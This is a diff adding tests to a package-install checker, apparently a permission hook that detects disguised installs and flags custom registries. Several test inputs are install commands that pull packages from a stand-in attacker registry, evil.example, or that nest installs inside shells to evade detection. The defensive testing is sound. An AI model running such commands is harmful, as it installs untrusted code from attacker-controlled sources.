@@ -8,7 +8,7 @@ import { tmpdir } from "node:os";
 import { join, dirname } from "node:path";
 import { fileURLToPath } from "node:url";
 import { hookPath } from "../scripts/test-via-gate.mjs";
-import { parseInstalls, assess } from "../scripts/pkg-check.mjs";
+import { parseInstalls, assess, fixturePath } from "../scripts/pkg-check.mjs";
 import { trustEntries, entriesOf } from "../scripts/trust-lib.mjs";
 
 const HERE = dirname(fileURLToPath(import.meta.url));
@@ -45,6 +45,32 @@ test("a bare install, ci, and unrelated commands name no packages", () => {
   for (const c of ["npm install", "npm ci", "npm test", "pip install -r requirements.txt", "git status", 'echo "npm install foo"']) {
     assert.deepEqual(parseInstalls(c).flatMap((x) => x.names), [], c);
   }
+});
+
+test("installs hidden inside shells, global flags and substitutions are still read", () => {
+  const names = (c) => parseInstalls(c).flatMap((x) => x.names);
+  assert.deepEqual(names('bash -c "npm install fake-xyz"'), ["fake-xyz"]);
+  assert.deepEqual(names("npm --prefix foo install fake-xyz"), ["fake-xyz"]);
+  assert.deepEqual(names("pip --quiet install fake-xyz"), ["fake-xyz"]);
+  assert.deepEqual(names("pnpm --filter web add fake-xyz"), ["fake-xyz"]);
+  assert.deepEqual(names("yarn --cwd app add fake-xyz"), ["fake-xyz"]);
+  assert.deepEqual(names("bun --cwd app add fake-xyz"), ["fake-xyz"]);
+  assert.deepEqual(names("uv --directory app add fake-xyz"), ["fake-xyz"]);
+  assert.deepEqual(names("poetry -C app add fake-xyz"), ["fake-xyz"]);
+  assert.deepEqual(names("cargo +nightly add fake-xyz"), ["fake-xyz"]);
+  assert.deepEqual(names('echo "$(npm i fake-xyz)"'), ["fake-xyz"]);
+  assert.deepEqual(names('sh -c "sh -c \'pip install fake-xyz\'"'), ["fake-xyz"]);
+});
+
+test("a custom registry or index is flagged", () => {
+  const custom = (c) => parseInstalls(c).flatMap((x) => x.customRegistry ?? []);
+  assert.equal(custom("npm install --registry=https://evil.example/ left-pad").length, 1);
+  assert.equal(custom("npm install --registry https://evil.example/ left-pad").length, 1);
+  assert.equal(custom("pip install --index-url https://evil.example/simple x").length, 1);
+  assert.equal(custom("pip install --extra-index-url https://evil.example/simple x").length, 1);
+  assert.equal(custom("pip install -i https://evil.example/simple x").length, 1);
+  assert.equal(custom("npm install --registry=https://registry.npmjs.org/ left-pad").length, 0);
+  assert.equal(custom("npm install left-pad").length, 0);
 });
 
 test("urls, git repos and local paths are flagged as not from the registry", () => {
@@ -91,6 +117,21 @@ test("asks about brand-new, barely used or script-running packages; allows estab
 test("asks about installs from a url or git repo; ignores everything unrelated", () => {
   assert.equal(pkgRun("npm install github:someone/thing", {}).permissionDecision, "ask");
   for (const c of ["npm test", "git commit -m 'npm install nothing-real'", "npm install", "ls"]) assert.equal(pkgRun(c, {}).permissionDecision, "allow", c);
+});
+
+test("asks about a custom registry, and about packages past the eighth that were not looked up", () => {
+  assert.equal(pkgRun("npm install --registry https://evil.example/ react", {}).permissionDecision, "ask");
+  const many = Array.from({ length: 9 }, (_, i) => `pkg${i}`);
+  const d = pkgRun(`npm install ${many.join(" ")}`, {});
+  assert.equal(d.permissionDecision, "ask");
+  assert.match(d.permissionDecisionReason, /9 packages/);
+  assert.equal(pkgRun(`npm install ${many.slice(0, 8).join(" ")}`, {}).permissionDecision, "allow");
+});
+
+test("the registry fixture is honoured only inside a test run", () => {
+  assert.equal(fixturePath({ KIT_REGISTRY_FIXTURE: "/x.json" }), null, "a stray variable in a real session must not replace the registry");
+  assert.equal(fixturePath({ KIT_REGISTRY_FIXTURE: "/x.json", NODE_TEST_CONTEXT: "child-v8" }), "/x.json");
+  assert.equal(fixturePath({ NODE_TEST_CONTEXT: "child-v8" }), null);
 });
 
 test("network trouble never blocks (unknown is allowed)", () => {
